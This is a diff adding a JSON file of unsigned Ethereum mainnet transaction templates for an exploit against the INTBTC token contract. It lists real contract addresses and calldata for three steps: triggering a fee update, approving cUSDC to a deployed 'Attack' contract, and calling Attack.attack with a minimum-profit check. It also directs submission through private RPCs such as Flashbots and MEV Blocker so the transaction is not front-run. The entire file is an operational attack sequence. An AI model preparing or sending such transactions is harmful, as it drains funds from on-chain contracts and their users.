@@ -1,0 +1,33 @@
+{
+  "chain_id": 1,
+  "network": "Ethereum mainnet",
+  "note": "Unsigned transaction templates only; no keys/signatures. Deploy Attack.sol first, then replace <ATTACK_CONTRACT> and <CUSDC_AMOUNT>; attack() calldata is atomic and must be submitted via private RPC.",
+  "transactions": [
+    {
+      "step": "optional_actualize_fee",
+      "from": "<SENDER_ADDRESS>",
+      "to": "0xb32c960c46f28059C2B5F1C3eCC2b9DD77aB0aA0",
+      "value": "0",
+      "data": "0x231e004e",
+      "decoded": "INTBTC.actualizeFee() (permissionless; not required separately because Attack.attack does it atomically)"
+    },
+    {
+      "step": "approve_cusdc_to_attack",
+      "from": "<SENDER_ADDRESS>",
+      "to": "0x39AA39c021dfbaE8faC545936693aC917d5E7563",
+      "value": "0",
+      "data_selector": "0x095ea7b3",
+      "decoded": "cUSDC.approve(<ATTACK_CONTRACT>, <CUSDC_AMOUNT_raw>)",
+      "note": "calldata must be ABI-encoded with the deployed Attack address and raw cUSDC amount (8 decimals)"
+    },
+    {
+      "step": "attack_atomic",
+      "from": "<SENDER_ADDRESS>",
+      "to": "<ATTACK_CONTRACT>",
+      "value": "0",
+      "data_selector": "0xe1fa7638",
+      "decoded": "Attack.attack(<CUSDC_AMOUNT_raw>, <MIN_PROFIT_WEI>)",
+      "note": "submit this single transaction via Flashbots Protect (REDACTED), MEV Blocker (https://rpc.mevblocker.io) or bloXroute private RPC; it is atomic and reverts if k<=D or cUSDC profit is not positive"
+    }
+  ]
+}
